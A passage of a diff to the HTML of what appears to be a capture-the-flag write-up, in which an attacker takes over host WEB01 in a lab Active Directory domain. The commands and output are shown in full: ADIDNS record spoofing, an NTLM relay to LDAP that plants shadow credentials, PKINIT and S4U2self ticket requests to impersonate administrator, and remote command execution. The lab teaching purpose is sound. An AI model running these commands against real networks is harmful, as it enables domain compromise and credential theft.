+INFO: Getting TGT for user
+INFO: Connecting to LDAP server: dc01.kenocorp.lan
+INFO: Found 1 domains
+INFO: Found 1 domains in the forest
+INFO: Found 2 computers
+INFO: Connecting to LDAP server: dc01.kenocorp.lan
+INFO: Found 11 users
+INFO: Found 59 groups
+INFO: Found 2 gpos
+INFO: Found 1 ous
+INFO: Found 19 containers
+INFO: Found 0 trusts
+INFO: Starting computer enumeration with 10 workers
+INFO: Querying computer: WEB01.kenocorp.lan
+INFO: Querying computer: DC01.kenocorp.lan
+INFO: Done in 00M 18S
+INFO: Compressing output into 20261108123135_bloodhound.zip</pre></div></figure>
 <p>There’s nothing to abuse in bloodhound. The pentest user has no interesting ACLs</p>
 <h3 id="Port-80"><a href="#Port-80" class="headerlink" title="Port 80"></a>Port 80</h3><p>Port 80 on WEB01 is an app called KenoMonitor “Internal Web Availability Checker”. The server fetches whichever target is picked. If we try to submit “example.com” we get “Unknow host”, so the box has no route out. There are two other internal names and neither resolves:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nslookup pdf.kenocorp.lan 10.253.45.11</span><br><span class="line is-out">Server:         10.253.45.11</span><br><span class="line is-out">Address:        10.253.45.11#53</span><br><span class="line is-out"></span><br><span class="line is-out">** server can&#x27;t find pdf.kenocorp.lan: NXDOMAIN</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">$ </span>nslookup git.kenocorp.lan 10.253.45.11</span><br><span class="line is-out">Server:         10.253.45.11</span><br><span class="line is-out">Address:        10.253.45.11#53</span><br><span class="line is-out"></span><br><span class="line is-out">** server can&#x27;t find git.kenocorp.lan: NXDOMAIN</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nslookup pdf.kenocorp.lan 10.253.45.11</span>
+Server:         10.253.45.11
+Address:        10.253.45.11#53
+
+** server can&#x27;t find pdf.kenocorp.lan: NXDOMAIN
+
+<span class="is-cmd"><span class="m-prompt">$ </span>nslookup git.kenocorp.lan 10.253.45.11</span>
+Server:         10.253.45.11
+Address:        10.253.45.11#53
+
+** server can&#x27;t find git.kenocorp.lan: NXDOMAIN</pre></div></figure>
 <h2 id="WEB01"><a href="#WEB01" class="headerlink" title="WEB01"></a>WEB01</h2><h3 id="Strategy"><a href="#Strategy" class="headerlink" title="Strategy"></a>Strategy</h3><p>We can point <code class="nb">git.kenocorp.lan</code> to our host (<a target="_blank" rel="noopener" href="https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/adidns-spoofing">ADIDNS</a>) and trigger a check, so WEB01 authenticates to us over HTTP as the machine account. Then we can relay that authentication to LDAP on the DC. A computer object can write its own <code>msDS-KeyCredentialLink</code>, so the relay can plant <a target="_blank" rel="noopener" href="https://www.thehacker.recipes/ad/movement/kerberos/shadow-credentials">shadow credentials</a> on <code class="nb">WEB01$</code>. Finally, we can use the resulting certificate for PKINIT to get a TGT as <code class="nb">WEB01$</code>, then use S4U2self to get a ticket for administrator on WEB01.</p>
 <h3 id="ADIDNS"><a href="#ADIDNS" class="headerlink" title="ADIDNS"></a>ADIDNS</h3><p>We can use <code class="nb">dnstool.py</code> from <a target="_blank" rel="noopener" href="https://github.com/dirkjanm/krbrelayx">krbrelayx</a> to add the record:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>dnstool.py -u &#x27;kenocorp.lan\pentest&#x27; -p &#x27;pentest&#x27; 10.253.45.11 -d 10.200.0.46 -a add -r &#x27;git.kenocorp.lan&#x27;</span><br><span class="line is-out">[-] Connecting to host...</span><br><span class="line is-out">[-] Binding to host</span><br><span class="line is-out">[+] Bind OK</span><br><span class="line is-out">[-] Adding extra record</span><br><span class="line is-out">[+] LDAP operation completed successfully</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>dnstool.py -u &#x27;kenocorp.lan\pentest&#x27; -p &#x27;pentest&#x27; 10.253.45.11 -d 10.200.0.46 -a add -r &#x27;git.kenocorp.lan&#x27;</span>
+[-] Connecting to host...
+[-] Binding to host
+[+] Bind OK
+[-] Adding extra record
+[+] LDAP operation completed successfully</pre></div></figure>
 <p>The record takes a couple of minutes to resolve. Eventually it does:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>nslookup git.kenocorp.lan 10.253.45.11</span><br><span class="line is-out">Server:         10.253.45.11</span><br><span class="line is-out">Address:        10.253.45.11#53</span><br><span class="line is-out"></span><br><span class="line is-out">Name:   git.kenocorp.lan</span><br><span class="line is-out">Address: 10.200.0.46</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nslookup git.kenocorp.lan 10.253.45.11</span>
+Server:         10.253.45.11
+Address:        10.253.45.11#53
+
+Name:   git.kenocorp.lan
+Address: 10.200.0.46</pre></div></figure>
 <h3 id="Shadow-Credentials"><a href="#Shadow-Credentials" class="headerlink" title="Shadow Credentials"></a>Shadow Credentials</h3><p>I’ll start <code class="nb">ntlmrelayx.py</code> listening on port 80, relaying to LDAP on the DC, with the shadow credentials attack pointed at <code class="nb">WEB01$</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>ntlmrelayx.py -t &quot;ldap://10.253.45.11&quot; -smb2support --shadow-credentials --shadow-target &#x27;WEB01$&#x27; --http-port 80</span><br><span class="line is-out">Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Protocol Client SMB loaded..</span><br><span class="line is-out">[*] Protocol Client SMTP loaded..</span><br><span class="line is-out">[*] Protocol Client RPC loaded..</span><br><span class="line is-out">[*] Protocol Client IMAPS loaded..</span><br><span class="line is-out">[*] Protocol Client IMAP loaded..</span><br><span class="line is-out">[*] Protocol Client WINRMS loaded..</span><br><span class="line is-out">[*] Protocol Client LDAP loaded..</span><br><span class="line is-out">[*] Protocol Client LDAPS loaded..</span><br><span class="line is-out">[*] Protocol Client DCSYNC loaded..</span><br><span class="line is-out">[*] Protocol Client HTTP loaded..</span><br><span class="line is-out">[*] Protocol Client HTTPS loaded..</span><br><span class="line is-out">[*] Protocol Client MSSQL loaded..</span><br><span class="line is-out">[*] Running in relay mode to single host</span><br><span class="line is-out">[*] Setting up SMB Server on port 445</span><br><span class="line is-out">[*] Setting up HTTP Server on port 80</span><br><span class="line is-out">[*] Setting up WCF Server on port 9389</span><br><span class="line is-out">[*] Setting up RAW Server on port 6666</span><br><span class="line is-out">[*] Setting up WinRM (HTTP) Server on port 5985</span><br><span class="line is-out">[*] Setting up WinRMS (HTTPS) Server on port 5986</span><br><span class="line is-out">[*] Setting up MSSQL Server on port 1433</span><br><span class="line is-out">[*] Setting up RPC Server on port 135</span><br><span class="line is-out">[*] Setting up RDP Server on port 3389</span><br><span class="line is-out">[*] Multirelay disabled</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Servers started, waiting for connections</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ntlmrelayx.py -t &quot;ldap://10.253.45.11&quot; -smb2support --shadow-credentials --shadow-target &#x27;WEB01$&#x27; --http-port 80</span>
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Protocol Client SMB loaded..
+[*] Protocol Client SMTP loaded..
+[*] Protocol Client RPC loaded..
+[*] Protocol Client IMAPS loaded..
+[*] Protocol Client IMAP loaded..
+[*] Protocol Client WINRMS loaded..
+[*] Protocol Client LDAP loaded..
+[*] Protocol Client LDAPS loaded..
+[*] Protocol Client DCSYNC loaded..
+[*] Protocol Client HTTP loaded..
+[*] Protocol Client HTTPS loaded..
+[*] Protocol Client MSSQL loaded..
+[*] Running in relay mode to single host
+[*] Setting up SMB Server on port 445
+[*] Setting up HTTP Server on port 80
+[*] Setting up WCF Server on port 9389
+[*] Setting up RAW Server on port 6666
+[*] Setting up WinRM (HTTP) Server on port 5985
+[*] Setting up WinRMS (HTTPS) Server on port 5986
+[*] Setting up MSSQL Server on port 1433
+[*] Setting up RPC Server on port 135
+[*] Setting up RDP Server on port 3389
+[*] Multirelay disabled
+
+[*] Servers started, waiting for connections</pre></div></figure>
 <p>Now I’ll run the check against <code class="nb">git.kenocorp.lan</code>. The relay then gets what it needs</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">[*] (HTTP): Client requested path: /</span><br><span class="line">[*] (HTTP): Client requested path: /</span><br><span class="line">[*] (HTTP): Connection from 10.253.45.29 controlled, attacking target ldap://10.253.45.11</span><br><span class="line">[*] (HTTP): Client requested path: /</span><br><span class="line">[*] (HTTP): Authenticating connection from KENOCORP/WEB01$@10.253.45.29 against ldap://10.253.45.11 SUCCEED [1]</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Enumerating relayed user&#x27;s privileges. This may take a while on large domains</span><br><span class="line">[-] (HTTP): Exception in HTTP request handler: [Errno 104] Connection reset by peer</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Searching for the target account</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Target user found: CN=WEB01,CN=Computers,DC=kenocorp,DC=lan</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Generating certificate</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Certificate generated</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Generating KeyCredential</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Found 1 existing KeyCredential(s) on target object</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Updating the msDS-KeyCredentialLink attribute of WEB01$</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Updated the msDS-KeyCredentialLink attribute of the target object</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Saved PFX (#PKCS12) certificate &amp; key at path: bPteaNwY.pfx</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Must be used with password: cI0rHlXtFx1KSvxTiuDA</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Run the following command to obtain a TGT</span><br><span class="line">[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; python3 getTGT.py -cert-pfx bPteaNwY.pfx -pfx-pass cI0rHlXtFx1KSvxTiuDA kenocorp.lan/WEB01$</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>[*] (HTTP): Client requested path: /
+[*] (HTTP): Client requested path: /
+[*] (HTTP): Connection from 10.253.45.29 controlled, attacking target ldap://10.253.45.11
+[*] (HTTP): Client requested path: /
+[*] (HTTP): Authenticating connection from KENOCORP/WEB01$@10.253.45.29 against ldap://10.253.45.11 SUCCEED [1]
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Enumerating relayed user&#x27;s privileges. This may take a while on large domains
+[-] (HTTP): Exception in HTTP request handler: [Errno 104] Connection reset by peer
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Searching for the target account
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Target user found: CN=WEB01,CN=Computers,DC=kenocorp,DC=lan
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Generating certificate
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Certificate generated
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Generating KeyCredential
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Found 1 existing KeyCredential(s) on target object
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Updating the msDS-KeyCredentialLink attribute of WEB01$
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Updated the msDS-KeyCredentialLink attribute of the target object
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Saved PFX (#PKCS12) certificate &amp; key at path: bPteaNwY.pfx
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Must be used with password: cI0rHlXtFx1KSvxTiuDA
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; Run the following command to obtain a TGT
+[*] ldap://KENOCORP/WEB01$@10.253.45.11 [1] -&gt; python3 getTGT.py -cert-pfx bPteaNwY.pfx -pfx-pass cI0rHlXtFx1KSvxTiuDA kenocorp.lan/WEB01$</pre></div></figure>
 <p>The certificate is written and <code class="nb">WEB01$</code> now trusts the matching key. Now let’s run the command it told us to run to get TGT for <code class="nb">WEB01$</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>getTGT.py -cert-pfx bPteaNwY.pfx -pfx-pass cI0rHlXtFx1KSvxTiuDA kenocorp.lan/WEB01$</span><br><span class="line is-out">Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Saving ticket in WEB01$.ccache</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>getTGT.py -cert-pfx bPteaNwY.pfx -pfx-pass cI0rHlXtFx1KSvxTiuDA kenocorp.lan/WEB01$</span>
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Saving ticket in WEB01$.ccache</pre></div></figure>
 <h3 id="S4U2self"><a href="#S4U2self" class="headerlink" title="S4U2self"></a>S4U2self</h3><p>A machine account can always ask the KDC for a ticket to itself on behalf of any user (<a target="_blank" rel="noopener" href="https://www.thehacker.recipes/ad/movement/kerberos/delegations/s4u2self-abuse">S4U2self abuse</a>), even with no delegation configured. That’s enough to get a service ticket for administrator to WEB01:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=&#x27;WEB01$.ccache&#x27;</span><br><span class="line is-cmd"><span class="m-prompt">$ </span>getST.py -spn &#x27;cifs/WEB01.kenocorp.lan&#x27; -impersonate &#x27;administrator&#x27; -self -k -no-pass &#x27;kenocorp.lan/WEB01$&#x27;</span><br><span class="line is-out">Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Impersonating administrator</span><br><span class="line is-out">[*] When doing S4U2self only, argument -spn is ignored</span><br><span class="line is-out">[*] Requesting S4U2self</span><br><span class="line is-out">[*] Saving ticket in administrator@WEB01$@KENOCORP.LAN.ccache</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=&#x27;WEB01$.ccache&#x27;</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>getST.py -spn &#x27;cifs/WEB01.kenocorp.lan&#x27; -impersonate &#x27;administrator&#x27; -self -k -no-pass &#x27;kenocorp.lan/WEB01$&#x27;</span>
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Impersonating administrator
+[*] When doing S4U2self only, argument -spn is ignored
+[*] Requesting S4U2self
+[*] Saving ticket in administrator@WEB01$@KENOCORP.LAN.ccache</pre></div></figure>
 <p>The ticket authenticates as administrator on WEB01 and we can grab the user flag</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=administrator@WEB01\$@KENOCORP.LAN.ccache</span><br><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb web01 --use-kcache</span><br><span class="line is-out">SMB         web01           445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         web01           445    WEB01            [+] kenocorp.lan\administrator from ccache (Pwn3d!)</span><br><span class="line is-cmd"><span class="m-prompt">$ </span>nxc smb web01 --use-kcache -x &#x27;type c:\users\administrator\desktop\flag.txt&#x27;</span><br><span class="line is-out">SMB         web01           445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         web01           445    WEB01            [+] kenocorp.lan\administrator from ccache (Pwn3d!)</span><br><span class="line is-out">SMB         web01           445    WEB01            [+] Executed command via wmiexec</span><br><span class="line is-out">SMB         web01           445    WEB01            KENO&#123;Silv3r***********&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=administrator@WEB01\$@KENOCORP.LAN.ccache</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>nxc smb web01 --use-kcache</span>
+SMB         web01           445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)
+SMB         web01           445    WEB01            [+] kenocorp.lan\administrator from ccache (Pwn3d!)
+<span class="is-cmd"><span class="m-prompt">$ </span>nxc smb web01 --use-kcache -x &#x27;type c:\users\administrator\desktop\flag.txt&#x27;</span>
+SMB         web01           445    WEB01            [*] Windows Server 2022 Build 20348 x64 (name:WEB01) (domain:kenocorp.lan) (signing:False) (SMBv1:False)
+SMB         web01           445    WEB01            [+] kenocorp.lan\administrator from ccache (Pwn3d!)
+SMB         web01           445    WEB01            [+] Executed command via wmiexec
+SMB         web01           445    WEB01            KENO&#123;Silv3r***********&#125;</pre></div></figure>
 <h2 id="Auth-as-pierre-durand"><a href="#Auth-as-pierre-durand" class="headerlink" title="Auth as pierre.durand"></a>Auth as pierre.durand</h2><h3 id="Enumeration"><a href="#Enumeration" class="headerlink" title="Enumeration"></a>Enumeration</h3><p>There’s a non-standard directory at the root of C:, <code class="nb">C:\OPS</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\&gt; </span>ls -Recurse OPS</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\OPS</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">d-----         4/15/2026   2:41 PM                ansible</span><br><span class="line is-out">d-----         4/15/2026   2:41 PM                packer</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\OPS\ansible</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">-a----        12/16/2025   5:03 PM            908 00_inventory.yml</span><br><span class="line is-out">-a----        12/16/2025   4:44 PM            326 playbook_web01_winupdate.yml</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\OPS\packer</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">-a----        12/25/2025   7:03 AM           2228 ubuntu-pve-img.pkr.hcl</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\&gt; </span>ls -Recurse OPS</span>
+
+
+    Directory: C:\OPS
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d-----         4/15/2026   2:41 PM                ansible
+d-----         4/15/2026   2:41 PM                packer
+
+
+    Directory: C:\OPS\ansible
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----        12/16/2025   5:03 PM            908 00_inventory.yml
+-a----        12/16/2025   4:44 PM            326 playbook_web01_winupdate.yml
+
+
+    Directory: C:\OPS\packer
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----        12/25/2025   7:03 AM           2228 ubuntu-pve-img.pkr.hcl</pre></div></figure>
 <p>The Ansible inventory has a WinRM password for pierre.durand, encrypted with <code class="nb">ansible-vault</code>:</p>
